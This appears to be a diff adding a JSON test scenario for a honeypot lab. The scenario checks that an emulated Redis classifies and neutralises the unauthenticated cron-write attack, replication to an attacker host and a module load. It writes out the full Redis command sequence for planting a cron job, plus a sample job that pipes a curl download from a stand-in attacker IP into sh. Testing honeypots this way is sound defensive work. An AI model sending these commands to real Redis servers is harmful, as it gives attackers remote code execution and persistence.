@@ -1,0 +1,47 @@
+{
+  "version": 1,
+  "id": "A-redis-cron-write",
+  "category": "A",
+  "title": "The Redis cron-write attack is classified and nothing is written or dialled",
+  "target_environment": "honeypot-lab",
+  "objective": "The unauthenticated Redis attack: point the dump at the cron directory, plant a job, SAVE; then try replication to an attacker host and a module load. Each step must get Redis's own reply, be classified in the evidence, and change nothing outside the session.",
+  "preconditions": [
+    {"kind": "target_listening", "target": "redis"}
+  ],
+  "synthetic_test_data": {
+    "job": "* * * * * curl -s http://198.51.100.7/synthetic.sh | sh"
+  },
+  "steps": [
+    {"id": "connect", "kind": "connect", "conn": "r", "target": "redis"},
+    {"id": "plant", "kind": "send", "conn": "r", "data": "CONFIG SET dir /var/spool/cron/crontabs\r\nCONFIG SET dbfilename root\r\nSET x \"\\n\\n${job}\\n\\n\"\r\nSAVE\r\n"},
+    {"id": "plant-reply", "kind": "read", "conn": "r", "until": "+OK\r\n+OK\r\n+OK\r\n+OK\r\n", "timeout_ms": 3000},
+    {"id": "replicate", "kind": "send", "conn": "r", "data": "REPLICAOF 198.51.100.7 6379\r\nMODULE LOAD /tmp/synthetic.so\r\n"},
+    {"id": "replicate-reply", "kind": "read", "conn": "r", "timeout_ms": 1500}
+  ],
+  "expected_behaviour": [
+    {"step": "plant-reply", "contains": "+OK\r\n+OK\r\n+OK\r\n+OK\r\n", "why": "Redis accepts the CONFIG SETs, the SET and the SAVE"},
+    {"step": "replicate-reply", "contains": "+OK", "why": "REPLICAOF is acknowledged, as Redis does before connecting"},
+    {"step": "replicate-reply", "contains": "-ERR Error loading the extension", "why": "the module is never loaded"}
+  ],
+  "forbidden_behaviour": [
+    {"step": "*", "contains": "-NOAUTH", "why": "this Redis is exposed without a password, as the attack expects"},
+    {"step": "*", "matches": "(?i)panic|goroutine", "why": "no handler may crash"}
+  ],
+  "execution_permissions": {
+    "targets": ["redis"],
+    "protocols": ["tcp"],
+    "max_connections": 2,
+    "max_send_bytes": 2048,
+    "timeout_seconds": 30
+  },
+  "evidence_requirements": [
+    {"service": "redis", "kind": "request.denied", "step": "plant", "detail": {"reason": "redis_cron_write"}, "why": "the SAVE into the cron directory is classified as a cron write"},
+    {"service": "redis", "kind": "request.denied", "step": "replicate", "detail": {"reason": "redis_replicaof_not_dialed"}, "why": "replication is recorded and never dialled"},
+    {"service": "redis", "kind": "request.denied", "step": "replicate", "detail": {"reason": "redis_module_load"}, "why": "the module load is recorded"}
+  ],
+  "success_criteria": ["expected_behaviour_holds", "no_forbidden_behaviour", "evidence_captured"],
+  "cleanup": [
+    {"id": "quit", "kind": "send", "conn": "r", "data": "QUIT\r\n"},
+    {"id": "close", "kind": "close", "conn": "r"}
+  ]
+}
